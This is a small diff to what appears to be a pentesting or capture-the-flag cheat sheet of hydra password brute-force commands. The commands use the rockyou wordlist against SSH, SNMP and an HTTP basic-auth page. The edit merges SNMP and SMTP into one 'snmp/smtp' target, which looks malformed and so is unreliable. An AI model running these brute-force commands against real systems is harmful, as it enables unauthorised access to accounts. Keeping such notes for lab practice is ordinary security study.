@@ -9,8 +9,8 @@
 ### ssh
 `hydra -l molly -P rockyou.txt $ip ssh -V `
 
-### snmp
-`hydra -P rockyou.txt -v $ip snmp`
+### snmp, smtp
+`hydra -P rockyou.txt -v $ip snmp/smtp`
 
 ### popup box
 `hydra -l bob -P rockyou.txt $ip http-get /protected`
